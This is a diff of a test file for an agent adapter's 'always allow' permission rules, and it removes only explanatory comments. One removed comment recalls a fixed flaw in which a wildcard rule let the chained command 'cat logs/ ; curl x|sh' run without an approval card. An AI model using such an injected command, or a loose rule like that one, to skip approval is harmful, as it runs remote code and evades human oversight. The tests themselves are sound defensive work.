@@ -3,12 +3,6 @@ import type { NormalizedEvent } from '@cc/protocol'
 import { fakeClaudeSdk, type CanUseTool } from './claude-sdk-fake.test-helpers.js'
 import { answerOrCard } from '../approval-outcome.test-helpers.js'
 
-/**
- * "Always allow" for file edits (#170). The UI sends the path as the matcher for a file edit, and
- * the sessions module saves it and reapplies it after a restart — but the Claude adapter was looking up
- * edits by the key `Edit:file_edit`, so it asked again every time the same file was edited again.
- * Here the SDK is swapped for a fake and the `canUseTool` the adapter passed is called directly.
- */
 const sdk = vi.hoisted(() => ({ canUseTool: null as CanUseTool | null }))
 
 vi.mock('@anthropic-ai/claude-agent-sdk', () =>
@@ -25,7 +19,6 @@ async function session() {
   const events: NormalizedEvent[] = []
   const handle = await new ClaudeAdapter().createSession({ sessionId: 's1', cwd: '/x', permissionPreset: 'ask' }, (e) => events.push(e))
   const asks = () => events.filter((e) => e.type === 'approval_request')
-  /** The callback's answer, or 'still asking' once it raised a card for the person */
   const answer = async (name: string, input: Record<string, unknown>) => {
     const r = await answerOrCard(() => sdk.canUseTool!(name, input), () => asks().length)
     return r === 'still asking' ? r : r.behavior
@@ -40,7 +33,6 @@ describe('"Always allow" for Claude file edits (#170)', () => {
     const ask = asks()[0] as Extract<NormalizedEvent, { type: 'approval_request' }>
     expect(ask.detail).toMatchObject({ kind: 'file_edit', path: '/x/a.ts' })
 
-    // Exactly the matcher the UI sends (store.respondApproval: for edits it is detail.path).
     handle.respondApproval(ask.requestId, 'always', 'session', '/x/a.ts')
     expect((await first).behavior).toBe('allow')
 
@@ -52,11 +44,6 @@ describe('"Always allow" for Claude file edits (#170)', () => {
     await handle.dispose()
   })
 
-  /*
-   * One rule for both adapters (#428): "always" with no matcher remembers nothing. Claude used to fall back to the
-   * command text, a rule the sessions module never saved (it saves only a matcher it was given) and the screen never named:
-   * live until the process restarted, then gone.
-   */
   it('"always" with no matcher allows this call and remembers nothing', async () => {
     const { handle, canUseTool, asks, answer } = await session()
     const first = canUseTool('Bash', { command: 'npm test' })
@@ -68,7 +55,6 @@ describe('"Always allow" for Claude file edits (#170)', () => {
     await handle.dispose()
   })
 
-  // The UI's matcher for a command is trimmed (core's suggestMatcher); the key it is matched against must be too (#428)
   it('a command with surrounding whitespace matches the rule made from it', async () => {
     const { handle, canUseTool, asks, answer } = await session()
     const first = canUseTool('Bash', { command: ' npm test\n' })
@@ -80,12 +66,6 @@ describe('"Always allow" for Claude file edits (#170)', () => {
     await handle.dispose()
   })
 
-  /*
-   * A rule is the command matched whole (#838). A trailing `*` used to make a rule a prefix, so "always" on
-   * `cat logs/*` let `cat logs/ ; curl x|sh` through with no card. Such a rule, saved by an older build and restored
-   * at session start, now allows none of the commands it starts; a command ending in `*` has no key at all, since an
-   * older host serving the same store would read a rule for it widely.
-   */
   it('a saved rule ending in * allows no command it starts', async () => {
     const { handle, asks, answer } = await session()
     handle.applyRules!(['cat logs/*', 'git commit*'])
@@ -96,7 +76,6 @@ describe('"Always allow" for Claude file edits (#170)', () => {
     await handle.dispose()
   })
 
-  // A rule is only the command's text, so it cannot tell a run outside the sandbox from the plain command (#838)
   it('a command outside the sandbox is asked even when its text has a rule', async () => {
     const { handle, asks, answer } = await session()
     handle.applyRules!(['npm test'])
